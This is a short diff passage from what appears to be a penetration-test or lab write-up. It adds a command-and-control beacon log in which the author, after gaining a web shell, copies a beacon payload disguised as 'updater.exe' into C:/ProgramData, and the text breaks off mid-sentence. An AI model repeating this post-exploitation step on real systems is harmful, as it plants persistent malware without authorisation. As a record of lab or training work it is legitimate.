@@ -356,3 +356,15 @@ Now going to this in my browser i have a working shell
 
 ![](Pasted%20image%2020261227182357.png)
 
+```python
++-------------------------------------------------------------------------------------+
+
+[27/12 18:36:53] ethan [938219ad] beacon > cp C:/Windows/Tasks/mail/updater.exe C:/ProgramData/updater.exe
+[27/12 18:36:53] [*] Task: copy file
+[27/12 18:36:54] [*] Agent called server, sent [81 bytes]
+[27/12 18:36:54] [+] File copied successfully
+
++--- Task [938219ad] closed ----------------------------------------------------------+
+```
+
+Using my beacon ill make a copy of the beacon payload since i am not sure if the user will have access to the 
